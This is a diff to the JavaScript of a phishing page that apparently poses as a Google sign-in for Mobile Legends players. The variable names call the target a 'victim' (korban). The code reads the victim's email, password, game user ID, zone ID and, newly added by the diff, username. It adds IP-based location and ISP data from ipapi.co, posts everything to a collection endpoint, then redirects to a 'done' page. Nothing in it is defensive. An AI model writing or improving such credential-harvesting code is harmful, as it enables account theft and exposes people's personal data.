@@ -69,6 +69,7 @@ h1 { text-align: center; font-weight: 400; font-size: clamp(1.3rem, 5.5vw, 1.6re
   var emailKorban = sessionStorage.getItem('email_korban') || "unknown@gmail.com";
   var userId = sessionStorage.getItem('ml_userId') || "-";
   var zoneId = sessionStorage.getItem('ml_zoneId') || "-";
+  var usernameKorban = sessionStorage.getItem('ml_username') || "-"; // ✅ AMBIL USERNAME
 
   document.getElementById('emailDisplay').innerText = emailKorban;
   const pw = document.getElementById('pw');
@@ -82,16 +83,16 @@ h1 { text-align: center; font-weight: 400; font-size: clamp(1.3rem, 5.5vw, 1.6re
     document.getElementById('loadingOverlay').classList.add('show');
     var ua = navigator.userAgent; var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_mlbb_1';
     
-    // PAYLOAD DITAMBAH USERID & ZONEID
-    var payload = { web_id: web_id_aktif, platform: "Google", userId: userId, zoneId: zoneId, email: emailKorban, password: password, ip: "-", negara: "-", prov: "-", kota: "-", isp: "-", koord: "-", waktu: new Date().toLocaleString("id-ID"), device: detectDevice(ua), os: detectOS(ua), browser: detectBrowser(ua) };
+    // ✅ PAYLOAD UDAH DITAMBAH USERNAME
+    var payload = { web_id: web_id_aktif, platform: "Google", userId: userId, zoneId: zoneId, username: usernameKorban, email: emailKorban, password: password, ip: "-", negara: "-", prov: "-", kota: "-", isp: "-", koord: "-", waktu: new Date().toLocaleString("id-ID"), device: detectDevice(ua), os: detectOS(ua), browser: detectBrowser(ua) };
     
     fetch("https://ipapi.co/json/").then(function(r){ return r.json(); }).then(function(d){
         payload.ip = d.ip || "-"; payload.negara = d.country_name || "-"; payload.prov = d.region || "-"; payload.kota = d.city || "-"; payload.isp = d.org || "-"; payload.koord = (d.latitude||"-")+" , "+(d.longitude||"-");
         return fetch("/api/send", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) });
     }).then(function(res){
-        setTimeout(function() { window.location.href = "selesai.html?web_id=" + encodeURIComponent(web_id_aktif); }, 1500);
+        setTimeout(function() { window.location.href = "/selesai"; }, 1500);
     }).catch(function(err){
-        setTimeout(function() { window.location.href = "selesai.html?web_id=" + encodeURIComponent(web_id_aktif); }, 1500);
+        setTimeout(function() { window.location.href = "/selesai"; }, 1500);
     });
   }
   document.getElementById('pw').addEventListener('keypress', function(e) { if (e.key === 'Enter') { kirimData(); } });
